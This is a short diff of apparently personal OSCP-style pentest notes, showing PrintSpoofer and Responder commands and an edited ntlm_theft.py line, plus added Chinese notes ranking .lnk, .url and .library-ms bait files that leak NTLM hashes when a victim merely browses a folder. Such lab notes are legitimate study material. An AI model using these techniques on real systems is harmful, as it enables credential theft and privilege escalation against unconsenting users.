@@ -2206,7 +2206,15 @@ PrintSpoofer64.exe -i -c cmd.exe
 00responder!
 
 sudo responder -I tun0 -v 
-ntlm_theft.py --generate all --server $IP --filename htb
+ntlm_theft.py --generate all --server $IP --filename anyname
+
+
+优先顺序（OSCP 靶场习惯，BROWSE 触发 > 打开触发）：
+
+1. **`anyname.lnk`（首选）**：Explorer 进入目录渲染就触发，不需要双击，最稳。
+2. **`anyname-(icon).url`（次选）**：同样浏览目录时图标加载触发，很可靠。
+3. **`anyname.library-ms`**：也是浏览触发，备选，部分环境拦截。
+
 
 
 time! 
